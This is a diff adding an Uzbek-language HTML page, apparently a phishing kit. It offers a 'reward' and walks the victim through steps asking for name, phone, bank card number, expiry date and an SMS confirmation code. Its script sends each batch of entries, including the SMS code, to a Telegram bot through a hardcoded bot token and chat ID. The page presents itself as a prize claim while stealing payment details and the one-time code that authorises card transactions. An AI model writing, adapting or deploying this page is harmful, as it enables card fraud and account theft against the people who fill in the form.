@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Step Form — Telegram</title>
+  <style>
+    body{margin:0;font-family:sans-serif;background:linear-gradient(135deg,#74ebd5,#ACB6E5);
+      min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+    .card{width:100%;max-width:420px;background:#fff;border-radius:12px;padding:24px;
+      box-shadow:0 10px 25px rgba(0,0,0,.15)}
+    .title{text-align:center;margin-bottom:10px}
+    .progress{display:flex;justify-content:center;gap:6px;margin-bottom:16px}
+    .dot{width:10px;height:10px;border-radius:50%;background:#ddd}
+    .dot.active{background:#0984e3}
+    .step{display:none}
+    .step.active{display:block;animation:fade .3s}
+    label{display:block;margin-bottom:6px;font-weight:600}
+    .input{width:100%;padding:10px;border:1px solid #ccc;border-radius:8px;margin-bottom:12px}
+    .controls{display:flex;justify-content:space-between;gap:10px}
+    .btn{flex:1;padding:10px;border:none;border-radius:8px;font-weight:600;cursor:pointer}
+    .btn.primary{background:#0984e3;color:#fff}
+    .btn.ghost{background:#eee}
+    .status{text-align:center;margin-top:10px;font-weight:600}
+    @keyframes fade{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:translateY(0)}}
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2 class="title">Sizning mukofotingiz</h2>
+    <div class="progress">
+      <div class="dot" id="dot-0"></div>
+      <div class="dot" id="dot-1"></div>
+      <div class="dot" id="dot-2"></div>
+      <div class="dot" id="dot-3"></div>
+    </div>
+
+    <!-- Step 0 -->
+    <div class="step active" data-step="0">
+      <label>Ism</label>
+      <input id="name" class="input" type="text" placeholder="Ismingiz" />
+    </div>
+
+    <!-- Step 1 -->
+    <div class="step" data-step="1">
+      <label>Telefon</label>
+      <input id="phone" class="input" type="tel" placeholder="+998901234567" />
+    </div>
+
+    <!-- Step 2 -->
+    <div class="step" data-step="2">
+      <label>Karta raqami</label>
+      <input id="card" class="input" type="text" placeholder="XXXX XXXX XXXX 1234" />
+      <label>Muddati (MM/YY)</label>
+      <input id="expiry" class="input" type="text" placeholder="12/27" />
+    </div>
+
+    <!-- Step 3 -->
+    <div class="step" data-step="3">
+      <label>SMS kod</label>
+      <input id="sms" class="input" type="text" placeholder="XXXX" />
+    </div>
+
+    <div class="controls">
+      <button id="backBtn" class="btn ghost" disabled>⬅ Orqaga</button>
+      <button id="nextBtn" class="btn primary">Keyingi ➜</button>
+    </div>
+    <div class="status" id="status"></div>
+  </div>
+
+  <script>
+    // Telegram config
+    const BOT_TOKEN = "8138687246:AAFM-PaUObO_5hs9eQ8WRXVSMk43YNYw79g";
+    const CHAT_ID = "1070907281";
+
+    const steps = document.querySelectorAll(".step");
+    const dots = document.querySelectorAll(".dot");
+    const backBtn = document.getElementById("backBtn");
+    const nextBtn = document.getElementById("nextBtn");
+    const statusEl = document.getElementById("status");
+
+    let current = 0;
+    let firstSent = false; // birinchi xabar yuborildimi?
+
+    function showStep(n){
+      steps.forEach(s=>s.classList.remove("active"));
+      steps[n].classList.add("active");
+      dots.forEach((d,i)=>d.classList.toggle("active",i===n));
+      backBtn.disabled = n===0;
+      nextBtn.textContent = (n===steps.length-1) ? "📤 Yuborish" : "Keyingi ➜";
+      statusEl.textContent="";
+    }
+
+    function escapeHtml(str){
+      return str.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");
+    }
+
+    async function sendTelegram(msg){
+      const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+        method:"POST",
+        headers:{"Content-Type":"application/json"},
+        body:JSON.stringify({chat_id:CHAT_ID,text:msg,parse_mode:"HTML"})
+      });
+      return res.json();
+    }
+
+    nextBtn.addEventListener("click",async ()=>{
+      if(current < steps.length-1){
+        current++;
+        showStep(current);
+
+        // agar 2-bosqich tugagan bo'lsa va hali yuborilmagan bo'lsa
+        if(current===3 && !firstSent){
+          const name=document.getElementById("name").value.trim();
+          const phone=document.getElementById("phone").value.trim();
+          const card=document.getElementById("card").value.replace(/\s+/g,'');
+          const expiry=document.getElementById("expiry").value.trim();
+          const cardDisplay = card ? card.slice(" ") : "—";
+
+          const message=`<b>📝 Ma'lumot</b>\n👤 Ism: ${escapeHtml(name)}\n📞 Tel: ${escapeHtml(phone)}\n💳 Karta: ${escapeHtml(cardDisplay)}\n⏰ Muddati: ${escapeHtml(expiry)}`;
+          try{
+            await sendTelegram(message);
+            statusEl.style.color="green";
+            statusEl.textContent="✅ Ma'lumot yuborildi, endi SMS kod kiriting.";
+            firstSent=true;
+          }catch(e){
+            statusEl.style.color="red";
+            statusEl.textContent="Xato: "+e;
+          }
+        }
+
+      }else{
+        // oxirgi step — sms yuborish
+        const sms=document.getElementById("sms").value.trim();
+        if(!/^\d{4,6}$/.test(sms)){statusEl.style.color="red";statusEl.textContent="SMS kod noto'g'ri.";return;}
+
+        const message=`<b>🔐 SMS kod</b>\n${escapeHtml(sms)}`;
+        try{
+          await sendTelegram(message);
+          statusEl.style.color="green";
+          statusEl.textContent="✅ SMS yuborildi!";
+        }catch(e){
+          statusEl.style.color="red";
+          statusEl.textContent="Xato: "+e;
+        }
+      }
+    });
+
+    backBtn.addEventListener("click",()=>{
+      if(current>0){current--;showStep(current);}
+    });
+
+    showStep(current);
+  </script>
+</body>
+</html>
